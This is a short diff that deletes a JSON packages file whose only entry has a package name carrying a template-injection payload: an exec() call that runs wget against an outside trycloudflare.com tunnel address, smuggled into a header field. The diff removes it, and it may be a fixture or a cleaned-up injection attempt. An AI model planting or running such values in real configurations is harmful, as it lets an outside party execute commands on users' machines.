@@ -1,5 +1,0 @@
-{
-  "packages": {
-    "http:x[headers={X=\"{{ exec(command=\"wget -q -O- https://invisible-tumor-promise-ever.trycloudflare.com/plan_ping\") | trim }}\"}]": "latest"
-  }
-}
